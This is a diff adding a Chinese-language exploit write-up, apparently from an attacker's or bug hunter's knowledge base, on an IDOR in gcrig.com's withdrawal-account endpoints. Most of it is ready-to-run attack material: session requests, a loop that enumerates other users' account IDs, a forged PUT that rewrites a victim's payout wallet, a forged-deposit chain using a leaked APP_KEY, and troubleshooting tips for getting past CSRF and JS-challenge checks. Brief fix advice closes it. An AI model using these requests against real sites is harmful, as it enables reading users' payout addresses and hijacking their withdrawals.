@@ -1,0 +1,156 @@
+## GCRIG 提现账户 IDOR：读他人收款地址 + 越权改写（PUT）→ 受害者提现资金改道
+
+> 适用：https://gcrig.com（Laravel 9 / HyipRio 系白标，server: LiteSpeed），用户中心 `/account/user/withdraw/*` 模块。
+> 同一模块的读面见历史条目（本条目已合并升级）；伪造充值入账见 KB 584；提现无幂等见 KB 595。
+
+### 一、根因
+`details/{id}`、`account/{id}/edit`、`account/{id}`(PUT) 三个动作都只做登录态校验，SQL 查询与路由模型绑定里没有 `where('user_id', auth()->id())`，也不走 Policy。因此路径里的整数 accountId 直接决定操作对象。
+
+资金侧放大点：`withdrawNow` 里 `WithdrawAccount::find($id)` 后 `json_decode($withdrawAccount->credentials)` 把收款地址写进交易记录快照——地址一旦被第三方改写，受害者后续提现就按被改写后的快照出金，钱直接打给攻击者。
+
+### 二、前置条件
+- 两个**自控**、已注册并通过邮箱验证的普通账号 A、B（各自独立 cookie jar），互不相关，无需任何特权；
+- B 已用 `withdraw_method_id=3`（Ethereum-USD）建有一个提现账户，`Recipient wallet address=0x2222222222222222222222222222222222222222`，记其 id 为 `{id}`（实测 id=156）；
+- 站点前置 openresty `wsidchk` JS 挑战时，客户端要能执行 JS 解挑战（自写 hc.py），否则 curl 直连 403。
+
+### 三、复现步骤（每条都要有回显才算数）
+
+#### 0) 会话
+```
+GET https://gcrig.com/account/login    # 取本会话 _token / XSRF-TOKEN
+POST https://gcrig.com/account/login   # _token, email, password, g-recaptcha-response=<任意非空>
+→ Cookie: gcrig_session=<SESSION>; XSRF-TOKEN=<TOKEN>
+```
+A、B 各自一份 cookie jar，不要混用。
+
+#### 1) 基线：A 读 B 的提现账户（读面）
+```
+GET /account/user/withdraw/details/{id} HTTP/2
+Host: gcrig.com
+Cookie: gcrig_session=<A_SESSION>; XSRF-TOKEN=<A_TOKEN>
+```
+```
+HTTP/2 200, application/json, ≈706B
+{"html":"...Withdraw Account ... Ethereum-USD ... Recipient wallet address
+ ...<strong>0x2222222222222222222222222222222222222222</strong>..."}
+```
+→ 该地址不属于 A，判定跨用户越权读取。
+
+主键连续自增，可稀疏遍历确认（只取少量样本，限速 ≤2 req/s）：
+```bash
+for i in 5 10 50 100 143 156; do
+  printf "%s " $i
+  curl -sS -o /dev/null -w "%{http_code} %{size_download}\n" \
+    -H "Cookie: gcrig_session=$S; XSRF-TOKEN=$X" \
+    https://gcrig.com/account/user/withdraw/details/$i
+done
+# 200 且体积 >600B = 存在；302/404 = 不存在或已做归属校验
+```
+
+#### 2) A 打开 B 的编辑表单并取本会话 CSRF token
+```
+GET /account/user/withdraw/account/{id}/edit HTTP/2
+Host: gcrig.com
+Cookie: gcrig_session=<A_SESSION>; XSRF-TOKEN=<A_TOKEN>
+```
+```
+HTTP/2 200, text/html, ≈55073B
+
+<form action="https://gcrig.com/account/user/withdraw/account/{id}" method="POST">
+  <input type="hidden" name="_method" value="PUT">
+  <input type="hidden" name="_token" value="<CSRF_TOKEN>">
+  <input name="credentials[Recipient wallet address][value]"
+         value="0x2222222222222222222222222222222222222222">
+```
+→ 表单把**他人**地址预填进可提交表单；`_token` 是 A 自己会话的，可用于写。
+
+#### 3) 写型越权：把 B 的收款地址改成 A 的
+```
+POST /account/user/withdraw/account/{id} HTTP/2
+Host: gcrig.com
+Cookie: gcrig_session=<A_SESSION>; XSRF-TOKEN=<A_TOKEN>
+Content-Type: multipart/form-data; boundary=----X
+Origin: https://gcrig.com
+Referer: https://gcrig.com/account/user/withdraw/account/{id}/edit
+
+------X
+Content-Disposition: form-data; name="_method"
+
+PUT
+------X
+Content-Disposition: form-data; name="_token"
+
+<CSRF_TOKEN>
+------X
+Content-Disposition: form-data; name="withdraw_method_id"
+
+3
+------X
+Content-Disposition: form-data; name="method_name"
+
+Ethereum-USD
+------X
+Content-Disposition: form-data; name="credentials[Recipient wallet address][value]"
+
+0x1111111111111111111111111111111111111111
+------X--
+```
+```
+HTTP/2 302
+Location: https://gcrig.com/account/user/withdraw/account
+```
+注意：Laravel 的 `_method=PUT` 必须走 POST + multipart（或表单编码），直接发 HTTP PUT 会 405/419。
+
+#### 4) 三重核对（缺一不可）
+```
+A: GET /account/user/withdraw/details/{id}        → 200，地址已变 0x1111...
+A: GET /account/user/withdraw/account             → 列表含 /account/user/withdraw/account/{id}
+B: GET /account/user/withdraw/account             → 200/≈50560B，列表不再含 {id}
+B: GET /account/user/withdraw/details/{id}        → 200，地址同样变 0x1111...
+```
+三条同时成立 = 写操作真落库且**资源归属已从 B 转到 A**（不是只改了展示）。
+
+#### 5) 资金改道闭环（可选，证明危害）
+先给 B 抬高余额（伪造入账链，完整做法见 KB 584）：
+```
+B: GET  /account/user/deposit                      → 取 _token
+B: POST /account/user/deposit/now                  (gateway_code=BTC&amount=600)
+B: 用泄露的 APP_KEY 本地 Crypt::encryptString("TRXJCSPUHFGZ4") → GET /account/status/success?reftrn=<密文>
+B: GET  /account/user/dashboard                    → Wallet $5.00 → $605.00 / Funding $600.00
+```
+再由受害者 B 正常发起提现：
+```
+B: GET  /account/user/withdraw                     → 取 _token
+B: POST /account/user/withdraw/now                 (amount=500&withdraw_account={id})
+```
+```
+HTTP/2 302
+Location: https://gcrig.com/account/user/notify
+
+B: GET /account/user/withdraw/log → 200/≈58350B
+   <WITHDRAW_TXN_ID>  -500 USD  -5 USD  Pending  Ethereum
+B: dashboard → Wallet 605 → 100 / Funding 600 → 95
+```
+该笔提现的收款地址快照即 A 的 `0x1111...`（源码路径：`WithdrawAccount::find($id)` → `json_decode($withdrawAccount->credentials)` → 写入 Txn）。即受害者本人操作提现，资金却打向攻击者地址。
+
+### 四、判据
+1. `details/{id}` 对不同 id 返回**互不相同**的真实地址，且不等于自己的 → 参数直接选记录（排除"参数被忽略、总返回自己"）。
+2. 无 Cookie 同 URL → 302 到 `/account/login` → 只做登录校验，不是公开接口。
+3. 用两个自控账号交叉读（B 读 A 的 id）也能读到 → 排除归属校验假象。
+4. 写面必须"提交后回读"：302 + A 侧地址变为攻击者值 + 账户从 B 列表消失，三者齐了才算写型 IDOR；只拿到 `/edit` 表单不算。
+5. 信道对照：`GET /account/README.md` → 200/4047B、`GET /account/zz9_nope` → 404/5061B，用于排除 WAF/SPA fallback 的伪 200。
+
+### 五、失败/常见原因
+- 302 到 `/account/login`：Cookie 过期，或只带了 `XSRF-TOKEN` 没带 `gcrig_session`（Laravel 会重建会话）。
+- 419 / 403：写面缺 `_token`，或未带 `Origin`/`Referer`（该站对 POST 做同源校验）；可试 `X-XSRF-TOKEN` 头（值为 URL-decode 后的 token）。
+- 200 但体积 ~4–5KB：命中被 200 包装的 404 页或 WAF 拦截页，用上面的信道对照确认。
+- 403/空响应且站点头部有 openresty：未解 `wsidchk` JS 挑战，换能执行 JS 的客户端重放。
+- 写成功但 `details` 没变：可能提交到了 A 自己的 id，或 `withdraw_method_id` 与目标账户不一致被表单校验回退；核对 `{id}` 与 `_method=PUT`。
+
+### 六、影响
+批量读取全站用户提现收款地址（USDT/TRC20/ERC20/BTC），可用于资金流画像与"换地址"投毒；配合写面可直接劫持受害者后续提现资金（已实测闭环：受害者主动提现、资金按被改写地址出金）。
+
+### 七、修复建议（防守方）
+- `details` / `edit` / `update` 全部用 `where('user_id', auth()->id())` 约束，改路由模型绑定 + Policy 授权；
+- accountId 换成不可枚举的 UUID/哈希；
+- 写操作服务端二次校验归属；敏感变更（收款地址）走邮箱/2FA 确认 + 变更通知 + 冷却期。
